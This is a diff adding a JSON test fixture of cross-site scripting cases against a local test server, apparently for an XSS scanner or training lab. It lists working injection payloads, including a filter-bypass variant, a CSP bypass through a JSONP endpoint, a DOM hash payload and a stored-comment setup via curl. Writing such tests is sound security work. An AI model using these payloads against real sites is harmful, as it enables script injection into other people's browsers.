@@ -1,0 +1,12 @@
+[
+  {"name": "between-tags",              "path": "/r/html",     "param": "q", "payload": "<svg onload=alert(document.domain)>",                                   "expect_msg": "127.0.0.1"},
+  {"name": "attribute-breakout",        "path": "/r/attr",     "param": "q", "payload": "\"><svg onload=alert(document.domain)>",                                 "expect_msg": "127.0.0.1"},
+  {"name": "js-string-breakout",        "path": "/r/js",       "param": "q", "payload": "'-alert(document.domain)-'",                                            "expect_msg": "127.0.0.1"},
+  {"name": "template-literal",          "path": "/r/tmpl",     "param": "q", "payload": "${alert(document.domain)}",                                             "expect_msg": "127.0.0.1"},
+  {"name": "filtered-waf-bypass",       "path": "/r/filtered", "param": "q", "payload": "<svg OnLoad=confirm(document.domain)>",                                 "expect_msg": "127.0.0.1"},
+  {"name": "filtered-blocked-NEGATIVE", "path": "/r/filtered", "param": "q", "payload": "<script>alert(document.domain)</script>",                              "expect_executed": false},
+  {"name": "csp-inline-blocked-NEG",    "path": "/r/csp",      "param": "q", "payload": "<svg onload=alert(document.domain)>",                                   "expect_executed": false},
+  {"name": "csp-jsonp-bypass",          "path": "/r/csp",      "param": "q", "payload": "\"><script src=\"/jsonp?callback=alert(document.domain)\"></script>",   "expect_msg": "127.0.0.1"},
+  {"name": "dom-hash-innerHTML",        "path": "/dom",        "hash": true, "payload": "<img src=x onerror=alert(document.domain)>",                            "expect_msg": "127.0.0.1"},
+  {"name": "stored-comment",            "setup": "curl -s -X POST http://127.0.0.1:8899/comment --data-urlencode 'comment=<img src=x onerror=alert(document.domain)>' -o /dev/null", "path": "/comments", "expect_msg": "127.0.0.1"}
+]
